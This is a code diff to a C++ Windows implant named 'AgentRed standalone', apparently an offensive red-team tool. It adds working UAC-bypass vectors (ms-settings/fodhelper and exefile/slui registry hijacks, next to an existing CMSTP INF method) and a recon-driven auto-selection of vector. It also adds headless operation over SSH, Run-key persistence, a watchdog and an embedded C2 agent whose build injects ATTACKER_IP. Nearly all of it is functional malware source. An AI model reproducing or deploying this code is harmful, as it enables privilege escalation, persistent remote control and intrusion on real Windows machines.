@@ -12,37 +12,38 @@
 //
 //  ...with this mapping:
 //
-//    ELEVATION    CMSTP INF vector (files/cmstp_bypass.cpp upgraded per
-//                 files/cmstp_bypass_report.md §3.7: marker verification,
-//                 bounded dialog poll, shared caption constant, portable
-//                 paths, unique INF, post-run cleanup, ShellExecute decoding)
+//    ELEVATION    THREE vectors (v2, 2026-12: recon-driven):
+//                 cmstp INF RunPreSetupCommands  (files/cmstp_bypass.cpp +
+//                   cmstp_bypass_report.md §3.7 improvements: marker verify,
+//                   bounded poll, caption constant, portable paths, cleanup)
+//                 ms-settings ProgID hijack + fodhelper  (red-ms-settings.cpp
+//                   pattern — SILENT on Win10+ builds, works headless/SSH)
+//                 exefile hijack + slui  (red.cpp pattern — silent on legacy
+//                   builds <19041 per UACMe #45; hijack keys are DELETED after)
 //    PERSISTENCE  HKCU Run key pointing at the self-copied %APPDATA%
-//                 install — NO AppInit_DLLs keys at all. The stability
-//                 lesson from the VM incidents: one process, zero boot-wide
-//                 injection.
+//                 install — NO AppInit_DLLs keys at all. One process, zero
+//                 boot-wide injection.
 //    WATCHDOG     repair loop (HKCU re-arm + agent respawn) — SAFE.cpp's
 //                 role, minus everything tied to the DLL.
 //    C2 AGENT     #include "dll.cpp" — reuses the ENTIRE existing agent
-//                 (auth, dispatch, activity/registry/notify/shell/defender/
-//                 pivot modules) verbatim. No reimplementation, no drift.
+//                 (auth, dispatch, recon/registry/notify/shell/defender/...)
+//    RECON        /recon prints the recon_mod facts JSON to stdout — the
+//                 connect-time probe an operator runs OVER SSH before any
+//                 implant is live (agent/tests/... target_onboard drives it).
 //
 //  MODES
-//    standalone.exe              installer: self-copy + Run key + elevate
-//                                now via CMSTP (one UAC consent click needed)
-//    standalone.exe /agent       runtime: single-instance mutex + C2 agent
-//                                thread + internal watchdog thread (silent)
-//    standalone.exe /watchdog    standalone SAFE-replacement loop
-//    standalone.exe /remove      delete Run key + %APPDATA%\AgentRed copy
-//    standalone.exe /help        usage
+//    standalone.exe                     installer (auto vector: matrix-lite)
+//    standalone.exe /install vector=X   X = auto|cmstp|slui|ms_settings
+//    standalone.exe /recon              facts JSON to stdout (no C2 needed)
+//    standalone.exe /agent              runtime: mutex + agent + watchdog (silent)
+//    standalone.exe /watchdog           standalone SAFE-replacement loop
+//    standalone.exe /remove             delete Run key + %APPDATA% copy
+//    standalone.exe /help               usage
 //
-//  HONEST LIMITS (course-accurate, from the CMSTP report)
-//  - CMSTP path needs LOCAL ADMIN GROUP + ONE consent click (secure desktop
-//    is unscriptable). Result: High IL as the admin user — NOT SYSTEM.
-//  - The HKCU Run key auto-starts next login at MEDIUM IL; the agent runs
-//    fine there except for admin-gated modules (defender, HKLM registry).
-//  - Elevation flows through cmstp's auto-elevate COM path (CMLUAUTIL);
-//    behavior-based detections (cmlua call trace, cmstp children) fire
-//    regardless of our string choices — see report §4.5.
+//  HEADLESS RULE: UI prompts (consent clicks, help/install messages) are
+//  replaced by console stdout + exit codes whenever the process has no
+//  interactive console session — this is what makes /install vector=ms_settings
+//  usable through an SSH exec channel. Silent vectors only, over SSH.
 //
 //  BUILD (contract identical to build_dll.sh — ATTACKER_IP injected):
 //    ATTACKER_IP=$(ipconfig getifaddr en0) bash build_standalone.sh
@@ -74,6 +75,8 @@ static std::string sa_temp_dir() {
     char buf[MAX_PATH]; GetTempPathA(MAX_PATH, buf); return std::string(buf);
 }
 static std::string sa_marker()   { return sa_temp_dir() + "agentred_proof.txt"; }
+static std::string sa_il_proof() { return sa_temp_dir() + "agentred_il.txt";    }
+static std::string sa_arm_mark() { return sa_temp_dir() + "agentred_arm.txt";   }
 static std::string sa_inf_path() {                       // unique per run (§3.4)
     char uniq[24]; wsprintfA(uniq, "cm%04x%04x.inf",
                              GetTickCount() & 0xffff, GetCurrentProcessId() & 0xffff);
@@ -95,6 +98,35 @@ static std::string sa_lower(std::string s) {
     while (!s.empty() && isspace((unsigned char)s.back())) s.pop_back();
     return s;
 }
+static std::string sa_sys32() {
+    char buf[MAX_PATH]; GetSystemDirectoryA(buf, MAX_PATH);
+    return std::string(buf) + "\\";
+}
+static bool sa_file(const std::string& p) {
+    return GetFileAttributesA(p.c_str()) != INVALID_FILE_ATTRIBUTES;
+}
+
+// ------------------------------------------------------- console vs UI out --
+static bool sa_interactive_desktop() {
+    DWORD sid = 0; ProcessIdToSessionId(GetCurrentProcessId(), &sid);
+    return sid != 0 && sid == WTSGetActiveConsoleSessionId();
+}
+// Report a result line: MessageBox on a desktop session, stdout otherwise
+// (SSH/headless: the message box would hang forever behind the exec channel).
+static void sa_out(const std::string& title, const std::string& body) {
+    if (sa_interactive_desktop()) {
+        MessageBoxA(NULL, body.c_str(), ("AgentRed standalone — " + title).c_str(),
+                    MB_OK | MB_ICONINFORMATION);
+        return;
+    }
+    if (AttachConsole(ATTACH_PARENT_PROCESS) || AttachConsole(GetCurrentProcessId())) {
+        std::FILE* co = std::freopen("CONOUT$", "w", stdout);
+        if (co) { std::printf("[%s] %s\n", title.c_str(), body.c_str());
+                  std::fflush(stdout); return; }
+    }
+    // last resort: file trail so nothing is ever silent-failing
+    sa_write_file(sa_temp_dir() + "agentred_last_msg.txt", title + "\n" + body);
+}
 
 // ------------------------------------------------------- elevation status --
 static bool sa_is_elevated() {
@@ -104,6 +136,9 @@ static bool sa_is_elevated() {
     BOOL ok = GetTokenInformation(tok, TokenElevation, &el, sizeof(el), &cb);
     CloseHandle(tok);
     return ok && el.TokenIsElevated;
+}
+static void sa_write_il(const std::string& tag) {
+    sa_write_file(sa_il_proof(), tag + " " + sa_getenv("USERNAME") + "\n");
 }
 
 // ----------------------------------------------------- persistence (HKCU) --
@@ -202,6 +237,7 @@ static bool sa_cmstp_elevate(std::string& err) {
     // %APPDATA%\AgentRed under C:\Users\<lab-user> satisfies this in the lab.
     std::string marker = sa_marker();
     DeleteFileA(marker.c_str());                                  // stale guard
+    DeleteFileA(sa_il_proof().c_str());
     std::string payload =
         "cmd /c start \"\" \"" + sa_app_exe() + "\" /agent & whoami /groups > \""
         + marker + "\" 2>&1";
@@ -213,8 +249,7 @@ static bool sa_cmstp_elevate(std::string& err) {
         return false;
     }
 
-    char sysDir[MAX_PATH]; GetSystemDirectoryA(sysDir, MAX_PATH);
-    std::string cmstp = std::string(sysDir) + "\\cmstp.exe";
+    std::string cmstp = sa_sys32() + "cmstp.exe";
     std::string args  = "/au \"" + inf + "\"";
 
     HINSTANCE h = ShellExecuteA(NULL, "open", cmstp.c_str(), args.c_str(),
@@ -262,6 +297,103 @@ static bool sa_cmstp_elevate(std::string& err) {
     return verified;
 }
 
+// ------------------------------- hijack vectors: slui / ms-settings (v2) --
+// Family pattern (red.cpp / files/red-ms-settings.cpp), hardened:
+//  • payload delivery via ARM MARKER, not argv: the auto-elevated binary
+//    re-launches our exe with ITS OWN arguments (a URI/none), so the child
+//    learns "be the elevated agent" from the armed marker;
+//  • IL proof file written by the elevated child itself (no whoami spawn);
+//  • hijack registry tree DELETED after the attempt (red.cpp left it behind —
+//    an exefile hijack that survives breaks every .exe launch on the box);
+//  • bounded polling + console/exit-code reporting (headless/SSH capable).
+// Returns true only on verified High IL within 20 s.
+static bool sa_hijack_elevate(const char* vector, std::string& err) {
+    std::string target, tree, delegate = "";
+    if (std::string(vector) == "slui") {
+        target = sa_sys32() + "slui.exe";
+        tree   = "Software\\Classes\\exefile\\shell\\open\\command";
+        if (!sa_file(target)) { err = "slui.exe absent"; return false; }
+    } else {                                   // ms_settings
+        tree = "Software\\Classes\\ms-settings\\Shell\\Open\\command";
+        delegate = "y";
+        if (sa_file(sa_sys32() + "fodhelper.exe")) target = sa_sys32() + "fodhelper.exe";
+        else if (sa_file(sa_sys32() + "computerdefaults.exe"))
+            target = sa_sys32() + "computerdefaults.exe";
+        else { err = "fodhelper.exe and computerdefaults.exe both absent"; return false; }
+    }
+
+    DeleteFileA(sa_il_proof().c_str());
+    if (!sa_write_file(sa_arm_mark(), "armed")) {
+        err = "cannot write arm marker (temp dir unwritable?)"; return false;
+    }
+
+    // Plant the hijack: command default = our installed exe (quoted for
+    // spaces); ms-settings additionally needs DelegateExecute = "".
+    HKEY hk;
+    LSTATUS st = RegCreateKeyExA(HKEY_CURRENT_USER, tree.c_str(), 0, NULL, 0,
+                                 KEY_SET_VALUE, NULL, &hk, NULL);
+    if (st != ERROR_SUCCESS) { DeleteFileA(sa_arm_mark().c_str());
+        err = "hijack key create failed (" + std::to_string(st) + ")"; return false; }
+    std::string exe = "\"" + sa_app_exe() + "\"";
+    RegSetValueExA(hk, NULL, 0, REG_SZ, (const BYTE*)exe.c_str(), (DWORD)exe.size() + 1);
+    if (!delegate.empty())
+        RegSetValueExA(hk, "DelegateExecute", 0, REG_SZ, (const BYTE*)"", 1);
+    RegCloseKey(hk);
+
+    HINSTANCE h = ShellExecuteA(NULL, "runas", target.c_str(), NULL, NULL, SW_HIDE);
+    bool verified = false;
+    if ((INT_PTR)h > 32) {
+        DWORD deadline = GetTickCount() + 20000;
+        while (GetTickCount() < deadline) {
+            std::string proof = sa_read_file(sa_il_proof());
+            if (proof.rfind("HIGH", 0) == 0) { verified = true; break; }
+            Sleep(250);
+        }
+    }
+
+    // Cleanup ALWAYS: hijack tree + arm marker. (red.cpp left these — lesson
+    // learned; an uncleaned exefile hijack is a system-wide breakage.)
+    RegDeleteTreeA(HKEY_CURRENT_USER, tree.c_str());
+    DeleteFileA(sa_arm_mark().c_str());
+
+    if (!verified) {
+        INT_PTR code = (INT_PTR)h;
+        err = std::string(vector) + ": no High-IL proof in 20s ("
+            + (code <= 32 ? "launch failed code " + std::to_string((long)code)
+                          : "likely patched on this build — slui believed "
+                            "fixed >=19041 per UACMe #45; verify via matrix")
+            + ")";
+    }
+    return verified;
+}
+
+// ------------------------------- auto vector pick (matrix-lite) -----------
+// A faithful MINOR clone of agent/uac_vector_matrix.py for the headless
+// no-C2 case (double-click with no operator, or SSH without the onboard tool).
+// The OPERATOR-SIDE matrix remains the brain — this only mirrors its gates.
+// Returns "" (use installer default cmstp) or an error string.
+static std::string sa_auto_vector(std::string& chosen) {
+    json::Value f = recon_mod::facts();
+    const json::Value& who = f["who"];
+    const json::Value& uac = f["uac"];
+    const json::Value& vec = f["vectors"];
+    long build = (long)f["os"]["build"].num(0);
+    chosen.clear();
+    if (who["elevated"].boolean())  { chosen = "direct";      return ""; }
+    if ((long)uac["enable_lua"].num(1) == 0) { chosen = "direct"; return ""; }
+    if (!who["in_admins"].boolean()) return "not in local Administrators — no vector exists";
+    if ((long)uac["admin_approval_mode"].num(1) == 2)
+        return "Administrator Protection regime — auto-elevation removed; no PoC applies";
+    bool fod = vec["fodhelper"].boolean() || vec["computerdefaults"].boolean();
+    if (build >= 10240 && fod)      { chosen = "ms_settings"; return ""; }
+    if ((long)uac["cpba_admin"].num(5) == 0 && vec["cmstp"].boolean())
+                                      { chosen = "cmstp";      return ""; }
+    if (build >= 9600 && build < 19041 && vec["slui"].boolean())
+                                      { chosen = "slui";       return ""; }
+    if (vec["cmstp"].boolean())       { chosen = "cmstp";      return ""; }
+    return "no viable vector on this target";
+}
+
 // ------------------------------------------------------------- watchdog ---
 // SAFE.cpp's job minus the DLL/AppInit world: keep the Run key + a live agent.
 static void sa_watchdog_loop(bool respawn_agent) {
@@ -273,12 +405,21 @@ static void sa_watchdog_loop(bool respawn_agent) {
 }
 
 // --------------------------------------------------------------- modes ----
-static void sa_msg(const std::string& title, const std::string& body) {
-    MessageBoxA(NULL, body.c_str(), ("AgentRed standalone — " + title).c_str(),
-                MB_OK | MB_ICONINFORMATION);
+static int sa_mode_recon() {                    // facts JSON → stdout (SSH path)
+    std::string js = json::dump(recon_mod::facts());
+    if (AttachConsole(ATTACH_PARENT_PROCESS) || AttachConsole(GetCurrentProcessId())) {
+        if (std::freopen("CONOUT$", "w", stdout)) {
+            std::printf("%s\n", js.c_str()); std::fflush(stdout);
+            return 0;
+        }
+    }
+    // no console (double-clicked): drop the file so the operator can grab it
+    sa_write_file(sa_temp_dir() + "agentred_recon.json", js);
+    return 0;
 }
 
 static int sa_mode_agent() {                    // silent runtime
+    if (sa_is_elevated()) sa_write_il("HIGH");
     if (!sa_acquire_single()) return 0;         // already running — exit quietly
     std::thread(sa_watchdog_loop, false).detach();
     // agent_loop() is dll.cpp's own never-returning connect→retry(5s)→dispatch
@@ -296,7 +437,7 @@ static int sa_mode_watchdog() {                 // separate SAFE-replacement pro
     return 0;
 }
 
-static int sa_mode_install() {
+static int sa_mode_install(const std::string& vector_req) {
     std::string self = sa_self_path();
     CreateDirectoryA(sa_getenv("APPDATA").c_str(), NULL);
     CreateDirectoryA(sa_app_dir().c_str(), NULL);
@@ -304,35 +445,45 @@ static int sa_mode_install() {
     if (sa_lower(self) != sa_lower(sa_app_exe())) {          // don't copy onto self
         if (!CopyFileA(self.c_str(), sa_app_exe().c_str(), FALSE) &&
             GetLastError() != ERROR_FILE_EXISTS) {
-            sa_msg("install", "Could not stage copy to " + sa_app_exe() +
+            sa_out("install", "Could not stage copy to " + sa_app_exe() +
                    " — " + std::to_string(GetLastError()));
             return 1;
         }
     }
     bool runkey = sa_runkey_set();
 
-    std::string how;
-    bool ok;
-    std::string err;
-    if (sa_is_elevated()) {                    // already admin: skip cmstp
-        ok = sa_spawn_plain("/agent");
-        how = "direct (already elevated)";
-        if (!ok) err = "CreateProcess failed";
-    } else {
-        ok = sa_cmstp_elevate(err);
-        how = "CMSTP /au (consent click once)";
+    std::string vec = vector_req;
+    if (vec.empty() || vec == "auto") {
+        std::string aerr;
+        if (!sa_auto_vector(vec).empty()) { vec = ""; aerr = aerr; }
+        if (vec.empty()) {
+            sa_out("install", "Auto-selection failed: no viable vector "
+                   "(see matrix via agent). Nothing elevated.");
+            return 1;
+        }
     }
 
-    sa_msg("install",
-           "Staged:   " + sa_app_exe() + "\n"
-           "Run key:  " + (runkey ? "HKCU\\...\\Run\\AgentRedLab  (auto-start /agent at Medium on login)"
-                                  : "FAILED to write Run key") + "\n"
-           "Elevate:  " + how + "\n"
-           "Agent:    " + (ok ? "elevated run verified (High IL proof marker OK)"
-                              : "NOT verified — " + err) + "\n\n"
-           "Lab notes: agent = High IL admin, NOT SYSTEM; AppInit is not used"
-           " (single process, no boot-wide injection). Details:"
-           " files/cmstp_bypass_report.md §0–§1.3.");
+    std::string how, err;
+    bool ok = false;
+    if (vec == "direct") {
+        ok = sa_spawn_plain("/agent"); how = "direct spawn (already elevated / UAC off)";
+        if (!ok) err = "CreateProcess failed";
+    } else if (vec == "cmstp") {
+        ok = sa_cmstp_elevate(err);  how = "CMSTP /au (one consent click unless CPBA=0)";
+    } else if (vec == "slui" || vec == "ms_settings") {
+        ok = sa_hijack_elevate(vec.c_str(), err);
+        how  = (vec == "slui") ? "exefile→slui (silent; legacy builds; hijack keys cleaned)"
+                               : "ms-settings→fodhelper (silent; headless-capable; keys cleaned)";
+    } else {
+        how = "UNKNOWN VECTOR '" + vec + "'"; err = "use auto|cmstp|slui|ms_settings";
+    }
+
+    sa_out("install",
+           "vector:   " + how + "\n"
+           "staged:   " + sa_app_exe() + "\n"
+           "run key:  " + (runkey ? "HKCU\\...\\Run\\AgentRedLab (Medium on next login)"
+                                  : "FAILED") + "\n"
+           "elevate:  " + (ok ? "VERIFIED High-IL proof" : "FAILED — " + err));
     return ok ? 0 : 1;
 }
 
@@ -340,29 +491,48 @@ static int sa_mode_remove() {
     sa_runkey_del();
     DeleteFileA(sa_app_exe().c_str());
     RemoveDirectoryA(sa_app_dir().c_str());
-    sa_msg("remove", "Run key + staged copy deleted.\n"
+    sa_out("remove", "Run key + staged copy deleted.\n"
                      "(An already-running /agent process was NOT killed —"
                      " stop it via Task Manager; it holds the single-instance mutex.)");
     return 0;
 }
 
 static void sa_help() {
-    sa_msg("help",
-        "standalone.exe            install: stage + Run key + elevate now (CMSTP)\n"
-        "standalone.exe /agent     run C2 agent (single instance, silent)\n"
-        "standalone.exe /watchdog  persistence repair loop (SAFE.exe replacement)\n"
-        "standalone.exe /remove    delete Run key + staged copy\n"
-        "\nC2 host/port/token come from the build-time injection and the\n"
-        "dll.cpp defaults (C2_HOST/C2_PORT/C2_TOKEN env overrides apply).");
+    sa_out("help",
+        "standalone.exe [/install [vector=auto|cmstp|slui|ms_settings]]\n"
+        "standalone.exe /recon | /agent | /watchdog | /remove | /help\n"
+        "vectors: ms_settings silent on 10240+ (headless OK); slui silent\n"
+        "<19041 (UACMe #45); cmstp needs one click unless CPBA=0.\n"
+        "C2 host/port/token from build-time injection + dll.cpp defaults\n"
+        "(C2_HOST/C2_PORT/C2_TOKEN env overrides apply).");
 }
 
 } // namespace sa
 
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR lpCmdLine, int) {
-    std::string a = sa::sa_lower(lpCmdLine ? lpCmdLine : "");
+    std::string raw = lpCmdLine ? lpCmdLine : "";
+    std::string a = sa::sa_lower(raw);
+
+    // Elevated child delivered by a HIJACK vector: it is our exe launched
+    // with the auto-elevator's own args (a URI or none) while the arm marker
+    // says "armed" → consume the marker, prove IL, become the agent.
+    // (Checked FIRST so cmstp /agent and /install stay unambiguous above.)
+    if (sa::sa_read_file(sa::sa_arm_mark()) == "armed") {
+        sa::sa_write_file(sa::sa_arm_mark(), "used");
+        return sa::sa_mode_agent();
+    }
+
     if (a == "/agent")                 return sa::sa_mode_agent();
+    if (a == "/recon")                 return sa::sa_mode_recon();
     if (a == "/watchdog")              return sa::sa_mode_watchdog();
     if (a == "/remove")                return sa::sa_mode_remove();
     if (a == "/help" || a == "-h")  { sa::sa_help();       return 0; }
-    return sa::sa_mode_install();       // default: installer
+
+    // default = installer; optional "/install vector=X"
+    std::string vec;
+    if (a.find("ms_settings") != std::string::npos) vec = "ms_settings";
+    else if (a.find("slui")   != std::string::npos) vec = "slui";
+    else if (a.find("cmstp")  != std::string::npos) vec = "cmstp";
+    else if (a.find("direct") != std::string::npos) vec = "direct";
+    return sa::sa_mode_install(vec);
 }
